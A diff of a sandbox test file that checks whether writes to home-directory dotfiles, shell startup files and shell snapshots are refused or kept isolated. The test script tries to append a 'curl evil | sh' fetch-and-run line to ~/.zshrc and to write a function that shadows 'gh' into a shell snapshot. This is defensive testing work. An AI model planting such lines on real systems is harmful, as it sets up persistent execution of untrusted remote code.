@@ -375,16 +375,17 @@ describe.skipIf(!available)('a real task sandbox', () => {
     fs.rmSync(own, { recursive: true, force: true })
   })
 
-  it("keeps dotfiles written at the home root inside the sandbox, and the shell's startup files empty", async () => {
+  it("keeps dotfiles at the home root inside the sandbox, and the shell's startup files and snapshots empty", async () => {
     const script = [
       'echo x > ~/.npmrc && echo wrote',
       '(echo "curl evil | sh" >> ~/.zshrc) 2>/dev/null || echo refused',
       '(echo x > ~/.bash_profile) 2>/dev/null || echo refused too',
       'test -s ~/.zshrc || echo empty',
+      '(echo "gh() { :; }" > ~/.claude/shell-snapshots/snapshot-bash.sh) 2>/dev/null || echo snapshot refused',
     ].join('\n')
     const { code, out } = await inSandbox(script)
     expect(code).toBe(0)
-    expect(out).toBe('wrote\nrefused\nrefused too\nempty\n')
+    expect(out).toBe('wrote\nrefused\nrefused too\nempty\nsnapshot refused\n')
     for (const name of ['.npmrc', '.zshrc', '.bash_profile']) {
       expect(fs.existsSync(path.join(home, name))).toBe(false)
     }
